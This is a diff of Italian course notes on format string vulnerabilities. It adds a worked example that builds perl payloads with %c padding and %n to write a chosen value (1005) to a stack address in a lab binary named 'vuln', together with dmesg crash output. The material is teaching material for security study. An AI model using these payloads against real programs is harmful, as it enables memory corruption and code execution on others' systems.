@@ -311,11 +311,15 @@ $ ./vuln "$(perl -e 'print "\xCC\xF6\xFF\xBF\01 %150\$n "')"
 Segmentation fault (core dumped)
 $ sudo dmesg
 ...
-[65942.587715] vuln[104423]: segfault at bffff6cc ip 00000000f7dd418f sp 00000000ffffc370 error 6 in libc.so.6[f7d97000+187000] likely on CPU 1 (core 1, socket 0)
+[65942.587715] vuln[104423]: segfault at bffff6cc ip 00000000f7dd418f sp 00000000ffffc370 
+error 6 in libc.so.6[f7d97000+187000] likely on CPU 1 (core 1, socket 0)
 ...
 ```
 è stata tentata un'operazione di upload all'indirizzo target!
 > **Nota bene**: error 6 nei log di dmesg significa PROT_WRITE su una pagina senza permesso di scrittura.
+
+Nelle slides del corso viene proposto anche un altro exploit
+> ### bla bla guarda stackoverflow
 
 ### Domanda 3: con %n possiamo scrivere solo il numero di caratteri che abbiamo stampato fin'ora. Come possiamo quindi stampare un numero arbitrario a nostra scelta?
 Useremo il segnaposto `%c` e la _minimum field width_: in pratica con il comando:
@@ -329,10 +333,21 @@ otteniamo la stringa `|0000000000000000000000000000000000000000000000000D|`
 > - 50 : il numero di flag (la cosiddetta _field width_, larghezza di campo)
 > - c: carattere di conversione, il terminatore del padding. In questo caso è 0x44, cioè D in hex.
 
+Quindi di base l'idea è che per caricare un valore in target devo stampare una stringa con _**tanti caratteri tali che il loro numero totale sia il valore stesso**_ da caricare. Voglio caricare 1000 in target? L'output generato deve essere lungo 1000 caratteri in totale.
 
+#### Esempio con vuln.c
+Se lancio `$ ./vuln "$(perl -e 'print "%1000c\xCC\xF6\xFF\xBF\01%150\$n"')"` quello che sto facendo è "carica 1005 dentro 0xBFFFFF6CC"
+```
+" %1000c   \xCC   \xF6   \xFF   \xBF   \01           %150\$n "
+ |------| |----| |----| |----| |----| |---|
+   1000     +1     +1     +1     +1    +1    = 1005
+```
+> I 1000 caratteri li ho messi "prima" in modo da non postare target dalla sua posizione nello spazio sullo stack allocato ad argv[], così %150\$n punta proprio al target definito prima.
+
+#### Esempio con vuln3.c
 
 ## Contromisure
-
+## Conclusioni
 
 
 
